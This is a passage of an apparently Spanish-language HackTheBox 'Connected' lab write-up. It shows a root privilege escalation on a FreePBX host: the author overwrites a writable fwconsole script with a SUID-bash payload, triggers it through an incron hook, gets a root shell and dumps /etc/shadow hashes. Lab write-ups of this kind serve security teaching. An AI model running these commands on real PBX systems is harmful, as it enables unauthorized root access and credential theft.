+drwxr-xr-x. 2 asterisk asterisk  169 Nov 30  2025 .
+drwxrwxr-x. 4 asterisk asterisk  141 Nov 30  2025 ..
+-rwxr-xr-x. 1 asterisk asterisk 2738 Nov  2  2023 README.md
+-rwxr-xr-x. 1 asterisk asterisk  216 Nov  2  2023 logrotate
+-rwxr-xr-x. 1 asterisk asterisk 1249 Nov  2  2023 switch-asterisk-version
+-rwxr-xr-x. 1 asterisk asterisk 3614 Nov  2  2023 upgrade-all-module
+-rwxr-xr-x. 1 asterisk asterisk 2221 Nov  2  2023 yum-check-updates
+-rwxr-xr-x. 1 asterisk asterisk 1324 Nov  2  2023 yum-run-update
+-rwxr-xr-x. 1 asterisk asterisk 2367 Nov  2  2023 yum-update-system
+
+/var/www/html/admin/modules/iotserver/hooks/:
+total 36
+drwxr-xr-x.  2 asterisk asterisk  117 Nov 30  2025 .
+drwxrwxr-x. 13 asterisk asterisk 4096 Nov 30  2025 ..
+-rwxr-xr-x.  1 asterisk asterisk 1148 Nov  2  2023 client-ctl
+-rwxr-xr-x.  1 asterisk asterisk 8759 Nov  2  2023 install-proxy-client
+-rwxr-xr-x.  1 asterisk asterisk  310 Nov  2  2023 logrotate
+-rwxr-xr-x.  1 asterisk asterisk  141 Nov  2  2023 remove
+-rwxr-xr-x.  1 asterisk asterisk  677 Nov  2  2023 uninstall
+-rwxr-xr-x.  1 asterisk asterisk 3361 Nov  2  2023 utils.php
+
+/var/www/html/admin/modules/oracle_connector/hooks/:
+total 8
+drwxr-xr-x.  2 asterisk asterisk   26 Nov 30  2025 .
+drwxrwxr-x. 11 asterisk asterisk 4096 Nov 30  2025 ..
+-rwxr-xr-x.  1 asterisk asterisk  722 Nov  2  2023 oc_logrotate
+
+/var/www/html/admin/modules/pbxmfa/hooks/:
+total 8
+drwxr-xr-x.  2 asterisk asterisk   23 Nov 30  2025 .
+drwxrwxr-x. 11 asterisk asterisk 4096 Nov 30  2025 ..
+-rwxr-xr-x.  1 asterisk asterisk  221 Nov  2  2023 logrotate
+
+/var/www/html/admin/modules/pms/hooks/:
+total 8
+drwxr-xr-x.  2 asterisk asterisk   27 Nov 30  2025 .
+drwxrwxr-x. 13 asterisk asterisk 4096 Nov 30  2025 ..
+-rwxr-xr-x.  1 asterisk asterisk  484 Nov  2  2023 pms_logrotate
+
+/var/www/html/admin/modules/queuestats/hooks/:
+total 8
+drwxr-xr-x.  2 asterisk asterisk   23 Nov 30  2025 .
+drwxrwxr-x. 10 asterisk asterisk 4096 Nov 30  2025 ..
+-rwxr-xr-x.  1 asterisk asterisk  449 Nov  2  2023 logrotate
+
+/var/www/html/admin/modules/restapps/hooks/:
+total 40
+drwxr-xr-x.  2 asterisk asterisk    46 Nov 30  2025 .
+drwxrwxr-x. 12 asterisk asterisk  4096 Nov 30  2025 ..
+-rwxr-xr-x.  1 asterisk asterisk   637 Nov  2  2023 logrotate
+-rwxr-xr-x.  1 asterisk asterisk 28839 Nov  2  2023 update-contacts
+
+/var/www/html/admin/modules/sangomaconnect/hooks/:
+total 56
+drwxr-xr-x.  2 asterisk asterisk   163 Nov 30  2025 .
+drwxrwxr-x. 14 asterisk asterisk  4096 Nov 30  2025 ..
+-rwxr-xr-x.  1 asterisk asterisk  1363 Nov  2  2023 client-ctl
+-rwxr-xr-x.  1 asterisk asterisk 10801 Nov  2  2023 fail2ban-generate
+-rwxr-xr-x.  1 asterisk asterisk  4965 Nov  2  2023 fail2ban-stop
+-rwxr-xr-x.  1 asterisk asterisk  9454 Nov  2  2023 install-proxy-client
+-rwxr-xr-x.  1 asterisk asterisk   783 Nov  2  2023 logrotate
+-rwxr-xr-x.  1 asterisk asterisk   144 Nov  2  2023 remove
+-rwxr-xr-x.  1 asterisk asterisk   685 Nov  2  2023 uninstall
+-rwxr-xr-x.  1 asterisk asterisk  2812 Nov  2  2023 utils.php
+
+/var/www/html/admin/modules/sangomacrm/hooks/:
+total 12
+drwxr-xr-x.  2 asterisk asterisk   46 Nov 30  2025 .
+drwxrwxr-x. 14 asterisk asterisk 4096 Nov 30  2025 ..
+-rwxr-xr-x.  1 asterisk asterisk  224 Nov  2  2023 logrotate
+-rwxr-xr-x.  1 asterisk asterisk  127 Nov  2  2023 yum-update-curl
+
+/var/www/html/admin/modules/sangomartapi/hooks/:
+total 4
+drwxr-xr-x. 2 asterisk asterisk  23 Nov 30  2025 .
+drwxrwxr-x. 5 asterisk asterisk 192 Nov 30  2025 ..
+-rwxr-xr-x. 1 asterisk asterisk 334 Nov  2  2023 logrotate
+
+/var/www/html/admin/modules/sms/hooks/:
+total 8
+drwxr-xr-x.  2 asterisk asterisk   23 Nov 30  2025 .
+drwxrwxr-x. 11 asterisk asterisk 4096 Nov 30  2025 ..
+-rwxr-xr-x.  1 asterisk asterisk  210 Nov  2  2023 logrotate
+
+/var/www/html/admin/modules/synologyabb/hooks/:
+total 60
+drwxr-xr-x. 2 asterisk asterisk   183 Nov 30  2025 .
+drwxrwxr-x. 9 asterisk asterisk  4096 Nov 30  2025 ..
+-rwxr-xr-x. 1 asterisk asterisk  4426 Nov  2  2023 get-cli-status
+-rwxr-xr-x. 1 asterisk asterisk  2275 Nov  2  2023 get-cli-version
+-rwxr-xr-x. 1 asterisk asterisk  2642 Nov  2  2023 hook.parse.args.php
+-rwxr-xr-x. 1 asterisk asterisk 17770 Nov  2  2023 run-install-agent
+-rwxr-xr-x. 1 asterisk asterisk  5133 Nov  2  2023 set-cli-create-connection
+-rwxr-xr-x. 1 asterisk asterisk  4598 Nov  2  2023 set-cli-logout
+-rwxr-xr-x. 1 asterisk asterisk  2688 Nov  2  2023 set-cli-reconnect
+
+/var/www/html/admin/modules/sysadmin/hooks/:
+total 548
+drwxr-xr-x.  2 asterisk asterisk  4096 Nov 30  2025 .
+drwxrwxr-x. 16 asterisk asterisk  4096 Nov 30  2025 ..
+-rwxr-xr-x.  1 asterisk asterisk  8521 Nov  2  2023 activate-licence
+-rwxr-xr-x.  1 asterisk asterisk 11576 Nov  2  2023 check_certif_validity
+-rwxr-xr-x.  1 asterisk asterisk 18308 Nov  2  2023 config-pnpd
+-rwxr-xr-x.  1 asterisk asterisk 22936 Nov  2  2023 config-postfix
+-rwxr-xr-x.  1 asterisk asterisk   102 Nov  2  2023 dump-iptables
+-rwxr-xr-x.  1 asterisk asterisk  2604 Nov  2  2023 fail2ban-apache-config
+-rwxr-xr-x.  1 asterisk asterisk 25363 Nov  2  2023 fail2ban-generate
+-rwxr-xr-x.  1 asterisk asterisk  5469 Nov  2  2023 fail2ban-getbanned
+-rwxr-xr-x.  1 asterisk asterisk  3751 Nov  2  2023 fail2ban-openvpn
+-rwxr-xr-x.  1 asterisk asterisk  1293 Nov  2  2023 fail2ban-start
+-rwxr-xr-x.  1 asterisk asterisk    83 Nov  2  2023 fail2ban-stop
+-rwxr-xr-x.  1 asterisk asterisk  1444 Nov  2  2023 generate-pem
+-rwxr-xr-x.  1 asterisk asterisk  4700 Nov  2  2023 get_sslprotocol
+-rwxr-xr-x.  1 asterisk asterisk  4299 Nov  2  2023 import-sslconf
+-rwxr-xr-x.  1 asterisk asterisk   673 Nov  2  2023 install-xactview-rpm
+-rwxr-xr-x.  1 asterisk asterisk   240 Nov  2  2023 packetcapture-capture
+-rwxr-xr-x.  1 asterisk asterisk    28 Nov  2  2023 poweroff
+-rwxr-xr-x.  1 asterisk asterisk    27 Nov  2  2023 reboot
+-rwxr-xr-x.  1 asterisk asterisk   387 Nov  2  2023 restart-apache
+-rwxr-xr-x.  1 asterisk asterisk   101 Nov  2  2023 support-vpn-restart
+-rwxr-xr-x.  1 asterisk asterisk 12757 Nov  2  2023 support-vpn-start
+-rwxr-xr-x.  1 asterisk asterisk   241 Nov  2  2023 support-vpn-stop
+-rwxr-xr-x.  1 asterisk asterisk   184 Nov  2  2023 sysadmin-update
+-rwxr-xr-x.  1 asterisk asterisk   363 Nov  2  2023 toggle-sshkeys-rpm
+-rwxr-xr-x.  1 asterisk asterisk  2316 Nov  2  2023 uninstall-scripts
+-rwxr-xr-x.  1 asterisk asterisk 12897 Nov  2  2023 update-dns
+-rwxr-xr-x.  1 asterisk asterisk   721 Nov  2  2023 update-dnsmasq
+-rwxr-xr-x.  1 asterisk asterisk 21278 Nov  2  2023 update-ftp
+-rwxr-xr-x.  1 asterisk asterisk 12700 Nov  2  2023 update-hostname
+-rwxr-xr-x.  1 asterisk asterisk 20480 Nov  2  2023 update-interface
+-rwxr-xr-x.  1 asterisk asterisk  5765 Nov  2  2023 update-licence
+-rwxr-xr-x.  1 asterisk asterisk 11686 Nov  2  2023 update-mdadm
+-rwxr-xr-x.  1 asterisk asterisk 38344 Nov  2  2023 update-ports
+-rwxr-xr-x.  1 asterisk asterisk 44963 Nov  2  2023 update-sslconf
+-rwxr-xr-x.  1 asterisk asterisk 12059 Nov  2  2023 update-timezone
+-rwxr-xr-x.  1 asterisk asterisk  9048 Nov  2  2023 update-timezone-no-restart
+-rwxr-xr-x.  1 asterisk asterisk 19280 Nov  2  2023 update-ups
+-rwxr-xr-x.  1 asterisk asterisk 36127 Nov  2  2023 update-vpnserver
+-rwxr-xr-x.  1 asterisk asterisk 20200 Nov  2  2023 update-vpnserver-add
+-rwxr-xr-x.  1 asterisk asterisk 12780 Nov  2  2023 update-vpnserver-delete
+-rwxr-xr-x.  1 asterisk asterisk 19353 Nov  2  2023 wifi-associate
+-rwxr-xr-x.  1 asterisk asterisk 17096 Nov  2  2023 wifi-scan
+
+/var/www/html/admin/modules/ucp/hooks/:
+total 8
+drwxr-xr-x.  2 asterisk asterisk   23 Nov 30  2025 .
+drwxrwxr-x. 10 asterisk asterisk 4096 Nov 30  2025 ..
+-rwxr-xr-x.  1 asterisk asterisk  473 Nov  2  2023 logrotate
+
+/var/www/html/admin/modules/vega/hooks/:
+total 20
+drwxr-xr-x. 2 asterisk asterisk    30 Nov 30  2025 .
+drwxrwxr-x. 9 asterisk asterisk  4096 Nov 30  2025 ..
+-rwxr-xr-x. 1 asterisk asterisk 14859 Nov  2  2023 vega-bridge-hook
+
+/var/www/html/admin/modules/vqplus/hooks/:
+total 8
+drwxr-xr-x.  2 asterisk asterisk   23 Nov 30  2025 .
+drwxrwxr-x. 14 asterisk asterisk 4096 Nov 30  2025 ..
+-rwxr-xr-x.  1 asterisk asterisk  289 Nov  2  2023 logrotate
+
+/var/www/html/admin/modules/xmpp/hooks/:
+total 24
+drwxr-xr-x.  2 asterisk asterisk  110 Nov 30  2025 .
+drwxrwxr-x. 11 asterisk asterisk 4096 Nov 30  2025 ..
+-rwxr-xr-x.  1 asterisk asterisk  278 Nov  2  2023 logrotate
+-rwxr-xr-x.  1 asterisk asterisk 2128 Nov  2  2023 mongodb-install
+-rwxr-xr-x.  1 asterisk asterisk   21 Nov  2  2023 mongodb-start
+-rwxr-xr-x.  1 asterisk asterisk 2072 Nov  2  2023 node-install
+-rwxr-xr-x.  1 asterisk asterisk 1854 Nov  2  2023 prosody-removal
+
+/var/www/html/admin/modules/zulu/hooks/:
+total 20
+drwxr-xr-x.  2 asterisk asterisk   48 Nov 30  2025 .
+drwxrwxr-x. 12 asterisk asterisk 4096 Nov 30  2025 ..
+-rwxr-xr-x.  1 asterisk asterisk 8449 Nov  2  2023 fail2ban-generate
+-rwxr-xr-x.  1 asterisk asterisk  280 Nov  2  2023 logrotate
+[asterisk@connected incron.d]$</code></pre></div></div><p>Para ejemplificar, tendriamos <code>[module_name].[hook_name]</code>, en el caso de reboot se crearia el archivo <code class=inline-code-path>/var/spool/asterisk/incron/sysadmin.reboot</code>. <code>incron</code> ejecutaria el hook:</p><div class=codeblock data-language=bash data-title data-symbol><div class=codeblock__header><span class=codeblock__title>bash</span></div><div class=codeblock__body><div class=highlight><pre tabindex=0 class=chroma><code class=language-bash data-lang=bash><span class=line><span class=ln>1</span><span class=cl><span class=o>[</span>asterisk@connected incron.d<span class=o>]</span>$ cat /var/www/html/admin/modules/sysadmin/hooks/reboot
+</span></span><span class=line><span class=ln>2</span><span class=cl><span class=c1>#!/bin/bash</span>
+</span></span><span class=line><span class=ln>3</span><span class=cl>
+</span></span><span class=line><span class=ln>4</span><span class=cl>/sbin/reboot
+</span></span><span class=line><span class=ln>5</span><span class=cl>
+</span></span><span class=line><span class=ln>6</span><span class=cl>You have new mail in /var/mail/asterisk
+</span></span><span class=line><span class=ln>7</span><span class=cl><span class=o>[</span>asterisk@connected incron.d<span class=o>]</span>$</span></span></code></pre></div></div></div><p>Sin embargo intentar modificar el hook/script directamente afectaria la ejecucion ya que se verifica el archivo <code>module.sig</code> por algun cambio realizado.</p><div class=codeblock data-language=bash data-title data-symbol><div class=codeblock__header><span class=codeblock__title>bash</span></div><div class=codeblock__body><div class=highlight><pre tabindex=0 class=chroma><code class=language-bash data-lang=bash><span class=line><span class=ln>1</span><span class=cl><span class=o>[</span>asterisk@connected incron.d<span class=o>]</span>$ cat /var/www/html/admin/modules/sysadmin/module.sig <span class=p>|</span> grep reboot
+</span></span><span class=line><span class=ln>2</span><span class=cl>hooks/reboot <span class=o>=</span> 905fde49ef92f8e7fd72c76e226bf8a1c8f09610d68a475c720a51a62afd4339
+</span></span><span class=line><span class=ln>3</span><span class=cl><span class=o>[</span>asterisk@connected incron.d<span class=o>]</span>$ </span></span></code></pre></div></div></div><p>Tambien, encontramos que existe un cronjob para el ejecutable <code class=inline-code-path>/usr/sbin/fwconsole</code> que se ejecuta cada minuto.</p><div class=codeblock data-language=bash data-title data-symbol><div class=codeblock__header><span class=codeblock__title>bash</span></div><div class=codeblock__body><div class=highlight><pre tabindex=0 class=chroma><code class=language-bash data-lang=bash><span class=line><span class=ln>1</span><span class=cl><span class=o>[</span>asterisk@connected /<span class=o>]</span>$ crontab -l
+</span></span><span class=line><span class=ln>2</span><span class=cl><span class=m>1</span> <span class=m>1</span> * * * /usr/sbin/fwconsole certificates --updateall -q 2&gt;<span class=p>&amp;</span><span class=m>1</span> &gt;/dev/null
+</span></span><span class=line><span class=ln>3</span><span class=cl>* <span class=m>4</span> * * * /usr/sbin/fwconsole util cleanplaybackcache -q
+</span></span><span class=line><span class=ln>4</span><span class=cl><span class=m>22</span> <span class=m>11</span> * * <span class=m>6</span> <span class=o>[</span> -e /usr/sbin/fwconsole <span class=o>]</span> <span class=o>&amp;&amp;</span> /usr/sbin/fwconsole ma listonline --sendemail -q &gt; /dev/null 2&gt;<span class=p>&amp;</span><span class=m>1</span>
+</span></span><span class=line><span class=ln>5</span><span class=cl><span class=m>22</span> <span class=m>13</span> * * <span class=m>6</span> <span class=o>[</span> -e /usr/sbin/fwconsole <span class=o>]</span> <span class=o>&amp;&amp;</span> /usr/sbin/fwconsole ma upgradeall --sendemail -q &gt; /dev/null 2&gt;<span class=p>&amp;</span><span class=m>1</span>
+</span></span><span class="line hl"><span class=ln>6</span><span class=cl>* * * * * <span class=o>[</span> -e /usr/sbin/fwconsole <span class=o>]</span> <span class=o>&amp;&amp;</span> /usr/sbin/fwconsole job --run --quiet 2&gt;<span class=p>&amp;</span><span class=m>1</span> &gt; /dev/null
+</span></span><span class=line><span class=ln>7</span><span class=cl><span class=o>[</span>asterisk@connected /<span class=o>]</span>$</span></span></code></pre></div></div></div><p>Este tiene un enlace simbolico a <code class=inline-code-path>/var/lib/asterisk/bin/fwconsole</code> en donde tenemos acceso de escritura. Su contenido es codigo PHP.</p><div class=codeblock data-language=bash data-title data-symbol><div class=codeblock__header><span class=codeblock__title>bash</span></div><div class=codeblock__body><div class=highlight><pre tabindex=0 class=chroma><code class=language-bash data-lang=bash><span class=line><span class=ln> 1</span><span class=cl><span class=o>[</span>asterisk@connected /<span class=o>]</span>$ ls -lah /usr/sbin/fwconsole
+</span></span><span class=line><span class=ln> 2</span><span class=cl>lrwxrwxrwx. <span class=m>1</span> root root <span class=m>31</span> Nov <span class=m>30</span>  <span class=m>2025</span> /usr/sbin/fwconsole -&gt; /var/lib/asterisk/bin/fwconsole
+</span></span><span class=line><span class=ln> 3</span><span class=cl><span class=o>[</span>asterisk@connected /<span class=o>]</span>$ ls -lah /var/lib/asterisk/bin/fwconsole
+</span></span><span class=line><span class=ln> 4</span><span class=cl>-rwxrwxr-x. <span class=m>1</span> asterisk asterisk 5.9K Nov  <span class=m>2</span>  <span class=m>2023</span> /var/lib/asterisk/bin/fwconsole
+</span></span><span class=line><span class=ln> 5</span><span class=cl><span class=o>[</span>asterisk@connected /<span class=o>]</span>$ file /var/lib/asterisk/bin/fwconsole
+</span></span><span class=line><span class=ln> 6</span><span class=cl>/var/lib/asterisk/bin/fwconsole: a /usr/bin/env php script, UTF-8 Unicode text executable
+</span></span><span class=line><span class=ln> 7</span><span class=cl><span class=o>[</span>asterisk@connected /<span class=o>]</span>$ head /var/lib/asterisk/bin/fwconsole
+</span></span><span class=line><span class=ln> 8</span><span class=cl><span class=c1>#!/usr/bin/env php</span>
+</span></span><span class=line><span class=ln> 9</span><span class=cl>&lt;?php
+</span></span><span class=line><span class=ln>10</span><span class=cl><span class=nv>$options</span> <span class=o>=</span> getopt<span class=o>(</span><span class=s2>&#34;&#34;</span>, array<span class=o>(</span><span class=s2>&#34;fix_zend&#34;</span><span class=o>))</span><span class=p>;</span>
+</span></span><span class=line><span class=ln>11</span><span class=cl>/* Optional. It’s better to <span class=k>do</span> it in the php.ini file */
+</span></span><span class=line><span class=ln>12</span><span class=cl>date_default_timezone_set<span class=o>(</span><span class=s1>&#39;America/Los_Angeles&#39;</span><span class=o>)</span><span class=p>;</span>
+</span></span><span class=line><span class=ln>13</span><span class=cl>
+</span></span><span class=line><span class=ln>14</span><span class=cl>//Bootstrap to give access to FreePBX internals
+</span></span><span class=line><span class=ln>15</span><span class=cl><span class=nv>$bootstrap_settings</span><span class=o>[</span><span class=s1>&#39;freepbx_auth&#39;</span><span class=o>]</span> <span class=o>=</span> false<span class=p>;</span>
+</span></span><span class=line><span class=ln>16</span><span class=cl><span class=nv>$bootstrap_settings</span><span class=o>[</span><span class=s1>&#39;fix_zend&#39;</span><span class=o>]</span> <span class=o>=</span> isset<span class=o>(</span><span class=nv>$options</span><span class=o>[</span><span class=s1>&#39;fix_zend&#39;</span><span class=o>])</span><span class=p>;</span>
+</span></span><span class=line><span class=ln>17</span><span class=cl>//Wrapped in a global try catch incase of zend errors
+</span></span><span class=line><span class=ln>18</span><span class=cl><span class=o>[</span>asterisk@connected /<span class=o>]</span>$</span></span></code></pre></div></div></div><p>Ademas, existe un hook que ejecuta especificamente este script.</p><div class=codeblock data-language=bash data-title data-symbol><div class=codeblock__header><span class=codeblock__title>bash</span></div><div class=codeblock__body><div class=highlight><pre tabindex=0 class=chroma><code class=language-bash data-lang=bash><span class=line><span class=ln> 1</span><span class=cl>/var/www/html/admin/modules/api/hooks/:
+</span></span><span class=line><span class=ln> 2</span><span class=cl>total <span class=m>12</span>
+</span></span><span class=line><span class=ln> 3</span><span class=cl>drwxr-xr-x.  <span class=m>2</span> asterisk asterisk   <span class=m>49</span> Nov <span class=m>30</span>  <span class=m>2025</span> .
+</span></span><span class=line><span class=ln> 4</span><span class=cl>drwxrwxr-x. <span class=m>15</span> asterisk asterisk <span class=m>4096</span> Nov <span class=m>30</span>  <span class=m>2025</span> ..
+</span></span><span class=line><span class=ln> 5</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk <span class=m>1249</span> Nov  <span class=m>2</span>  <span class=m>2023</span> fwconsole-commands
+</span></span><span class=line><span class=ln> 6</span><span class=cl>-rwxr-xr-x.  <span class=m>1</span> asterisk asterisk  <span class=m>216</span> Nov  <span class=m>2</span>  <span class=m>2023</span> logrotate
+</span></span><span class=line><span class=ln> 7</span><span class=cl>
+</span></span><span class=line><span class=ln> 8</span><span class=cl><span class=o>[</span>asterisk@connected html<span class=o>]</span>$ cat /var/www/html/admin/modules/api/hooks/fwconsole-commands <span class=p>|</span> grep fwconsole
+</span></span><span class=line><span class=ln> 9</span><span class=cl>	<span class=nv>$cmd</span> <span class=o>=</span> <span class=s2>&#34;/usr/sbin/fwconsole </span><span class=nv>$command</span><span class=s2> 2&gt;&amp;1&#34;</span><span class=p>;</span>
+</span></span><span class=line><span class=ln>10</span><span class=cl><span class=o>[</span>asterisk@connected html<span class=o>]</span>$</span></span></code></pre></div></div></div><p>Agregamos comandos a ejecutar como root dentro de <code>fwconsole</code>, para realizar una copia de bash agregandole el bit SUID.</p><div class=codeblock data-language=bash data-title data-symbol><div class=codeblock__header><span class=codeblock__title>bash</span></div><div class=codeblock__body><div class=highlight><pre tabindex=0 class=chroma><code class=language-bash data-lang=bash><span class=line><span class=ln>1</span><span class=cl><span class=o>[</span>asterisk@connected /<span class=o>]</span>$ <span class=nb>echo</span> -e <span class=s1>&#39;#!/bin/bash\ncp /usr/bin/bash /usr/bin/sc; chmod +s /usr/bin/sc&#39;</span> &gt; /var/lib/asterisk/bin/fwconsole
+</span></span><span class=line><span class=ln>2</span><span class=cl><span class=o>[</span>asterisk@connected /<span class=o>]</span>$ cat /var/lib/asterisk/bin/fwconsole
+</span></span><span class=line><span class=ln>3</span><span class=cl>cat /var/lib/asterisk/bin/fwconsole
+</span></span><span class=line><span class=ln>4</span><span class=cl><span class=c1>#!/bin/bash</span>
+</span></span><span class=line><span class=ln>5</span><span class=cl>cp /usr/bin/bash /usr/bin/sc<span class=p>;</span> chmod +s /usr/bin/sc
+</span></span><span class=line><span class=ln>6</span><span class=cl><span class=o>[</span>asterisk@connected /<span class=o>]</span>$ chmod +x /var/lib/asterisk/bin/fwconsole
+</span></span><span class=line><span class=ln>7</span><span class=cl><span class=o>[</span>asterisk@connected /<span class=o>]</span>$</span></span></code></pre></div></div></div><p>Creamos el archivo <code>api.fwconsole-commands</code>, incron ejecutaria el hook (<code class=inline-code-path>/var/www/html/admin/modules/api/hooks/fwconsole-commands</code>) y este ultimo <code class=inline-code-path>/var/lib/asterisk/bin/fwconsole</code> ejecutando los comandos definidos.</p><div class=codeblock data-language=bash data-title data-symbol><div class=codeblock__header><span class=codeblock__title>bash</span></div><div class=codeblock__body><div class=highlight><pre tabindex=0 class=chroma><code class=language-bash data-lang=bash><span class=line><span class=ln>1</span><span class=cl><span class=o>[</span>asterisk@connected html<span class=o>]</span>$ touch /var/spool/asterisk/incron/api.fwconsole-commands
+</span></span><span class=line><span class=ln>2</span><span class=cl><span class=o>[</span>asterisk@connected html<span class=o>]</span>$ ls -lah /usr/bin/sc
+</span></span><span class=line><span class=ln>3</span><span class=cl>-rwsr-sr-x <span class=m>1</span> root root 942K Jun  <span class=m>7</span> 01:28 /usr/bin/sc
+</span></span><span class=line><span class=ln>4</span><span class=cl><span class=o>[</span>asterisk@connected html<span class=o>]</span>$</span></span></code></pre></div></div></div><p>Ejecutamos este ultimo con la flag <code class=inline-code-flag>-p</code> logrando acceso root y a la flag <code>root.txt</code>.</p><div class=codeblock data-language=bash data-title data-symbol><div class=codeblock__header><span class=codeblock__title>bash</span></div><div class=codeblock__body><div class=highlight><pre tabindex=0 class=chroma><code class=language-bash data-lang=bash><span class=line><span class=ln>1</span><span class=cl><span class=o>[</span>asterisk@connected html<span class=o>]</span>$ /usr/bin/sc -p
+</span></span><span class=line><span class=ln>2</span><span class=cl>/usr/bin/sc -p
+</span></span><span class=line><span class=ln>3</span><span class=cl>sc-4.2# whoami<span class=p>;</span>id
+</span></span><span class=line><span class=ln>4</span><span class=cl>root
+</span></span><span class=line><span class=ln>5</span><span class=cl><span class=nv>uid</span><span class=o>=</span>999<span class=o>(</span>asterisk<span class=o>)</span> <span class=nv>gid</span><span class=o>=</span>1000<span class=o>(</span>asterisk<span class=o>)</span> <span class=nv>euid</span><span class=o>=</span>0<span class=o>(</span>root<span class=o>)</span> <span class=nv>egid</span><span class=o>=</span>0<span class=o>(</span>root<span class=o>)</span> <span class=nv>groups</span><span class=o>=</span>0<span class=o>(</span>root<span class=o>)</span>,1000<span class=o>(</span>asterisk<span class=o>)</span>
+</span></span><span class=line><span class=ln>6</span><span class=cl>sc-4.2# <span class=nb>cd</span> /root
+</span></span><span class=line><span class=ln>7</span><span class=cl>sc-4.2# cat root.txt
+</span></span><span class=line><span class=ln>8</span><span class=cl>689dfd324313c03ca8bbafa427ea9196
+</span></span><span class=line><span class=ln>9</span><span class=cl>sc-4.2#</span></span></code></pre></div></div></div><h2 id=loot>Loot</h2><h3 id=hashes>Hashes</h3><p>Realizamos la lectura del archivo <code class=inline-code-path>/etc/shadow</code>.</p><div class=codeblock data-language=bash data-title data-symbol><div class=codeblock__header><span class=codeblock__title>bash</span></div><div class=codeblock__body><div class=highlight><pre tabindex=0 class=chroma><code class=language-bash data-lang=bash><span class=line><span class=ln> 1</span><span class=cl>sc-4.2# cat /etc/shadow
+</span></span><span class=line><span class=ln> 2</span><span class=cl>root:<span class=nv>$1$UK</span>/WQOJE<span class=nv>$wHXLboA</span>.E/Ft95TwUyigK/:20600:0:99999:7:::
+</span></span><span class=line><span class=ln> 3</span><span class=cl>bin:*:18353:0:99999:7:::
+</span></span><span class=line><span class=ln> 4</span><span class=cl>daemon:*:18353:0:99999:7:::
+</span></span><span class=line><span class=ln> 5</span><span class=cl>adm:*:18353:0:99999:7:::
+</span></span><span class=line><span class=ln> 6</span><span class=cl>lp:*:18353:0:99999:7:::
+</span></span><span class=line><span class=ln> 7</span><span class=cl>sync:*:18353:0:99999:7:::
+</span></span><span class=line><span class=ln> 8</span><span class=cl>shutdown:*:18353:0:99999:7:::
+</span></span><span class=line><span class=ln> 9</span><span class=cl>halt:*:18353:0:99999:7:::
+</span></span><span class=line><span class=ln>10</span><span class=cl>mail:*:18353:0:99999:7:::
+</span></span><span class=line><span class=ln>11</span><span class=cl>operator:*:18353:0:99999:7:::
+</span></span><span class=line><span class=ln>12</span><span class=cl>games:*:18353:0:99999:7:::
+</span></span><span class=line><span class=ln>13</span><span class=cl>ftp:*:18353:0:99999:7:::
+</span></span><span class=line><span class=ln>14</span><span class=cl>nobody:*:18353:0:99999:7:::
+</span></span><span class=line><span class=ln>15</span><span class=cl>asterisk:<span class=nv>$1$ZktEll0d$6</span>lec7CDdxmMmdmp23b2As.:20598::::::
+</span></span><span class=line><span class=ln>16</span><span class=cl>tcpdump:!!:20422::::::
+</span></span><span class=line><span class=ln>17</span><span class=cl>systemd-network:!!:20422::::::
+</span></span><span class=line><span class=ln>18</span><span class=cl>dbus:!!:20422::::::
+</span></span><span class=line><span class=ln>19</span><span class=cl>polkitd:!!:20422::::::
+</span></span><span class=line><span class=ln>20</span><span class=cl>libstoragemgmt:!!:20422::::::
+</span></span><span class=line><span class=ln>21</span><span class=cl>openvpn:!!:20422::::::
+</span></span><span class=line><span class=ln>22</span><span class=cl>ntp:!!:20422::::::
+</span></span><span class=line><span class=ln>23</span><span class=cl>unbound:!!:20422::::::
+</span></span><span class=line><span class=ln>24</span><span class=cl>sshd:!!:20422::::::
+</span></span><span class=line><span class=ln>25</span><span class=cl>avahi:!!:20422::::::
+</span></span><span class=line><span class=ln>26</span><span class=cl>mysql:!!:20422::::::
+</span></span><span class=line><span class=ln>27</span><span class=cl>abrt:!!:20422::::::
+</span></span><span class=line><span class=ln>28</span><span class=cl>rpc:!!:20422:0:99999:7:::
+</span></span><span class=line><span class=ln>29</span><span class=cl>postfix:!!:20422::::::
+</span></span><span class=line><span class=ln>30</span><span class=cl>mongodb:!!:20422::::::
+</span></span><span class=line><span class=ln>31</span><span class=cl>chrony:!!:20422::::::
+</span></span><span class=line><span class=ln>32</span><span class=cl>redis:!!:20422::::::
+</span></span><span class=line><span class=ln>33</span><span class=cl>tss:!!:20422::::::
+</span></span><span class=line><span class=ln>34</span><span class=cl>radiusd:!!:20422::::::
+</span></span><span class=line><span class=ln>35</span><span class=cl>apache:!!:20422::::::
+</span></span><span class=line><span class=ln>36</span><span class=cl>_laurel:!!:20594::::::
+</span></span><span class=line><span class=ln>37</span><span class=cl>sc-4.2#</span></span></code></pre></div></div></div></div><div class=share><span>Share on</span>
+<a href="https://twitter.com/intent/tweet?url=https%3a%2f%2fsckull.github.io%2fposts%2fconnected%2f&text=HackTheBox%20-%20Connected" target=_blank rel=noopener title=Twitter aria-label=Twitter><svg viewBox="0 0 32 32" aria-hidden="true"><path fill="currentColor" d="M28 8.558594C27.117188 8.949219 26.167969 9.214844 25.171875 9.332031c1.015625-.609375 1.796875-1.574219 2.164063-2.722656-.949218999999999.5625-2.003907.972656-3.125 1.195313C23.3125 6.847656 22.03125 6.246094 20.617188 6.246094c-2.71875.0-4.925782 2.207031-4.925782 4.925781C15.691406 11.558594 15.734375 11.933594 15.820312 12.292969c-4.09375-.203125-7.722656-2.164063-10.148437-5.144531C5.246094 7.875 5.003906 8.722656 5.003906 9.625c0 1.707031.867188000000001 3.214844 2.191406 4.097656C6.386719 13.695312 5.628906 13.476562 4.964844 13.105469c0 .0234370000000013.0.0429690000000011.0.0625.0 2.386719 1.695312 4.378906 3.949218 4.828125C8.5 18.109375 8.066406 18.171875 7.617188 18.171875c-.316407.0-.628907-.03125-.925782-.0898439999999994.625 1.957031 2.445313 3.378907 4.597656 3.421875-1.683593 1.320313-3.808593 2.105469-6.113281 2.105469C4.777344 23.609375 4.386719 23.585938 4 23.539062c2.179688 1.398438 4.765625 2.214844 7.546875 2.214844 9.058594.0 14.011719-7.503906 14.011719-14.011718C25.558594 11.53125 25.550781 11.316406 25.542969 11.105469 26.503906 10.410156 27.339844 9.542969 28 8.558594zm0 0"/></svg></a>
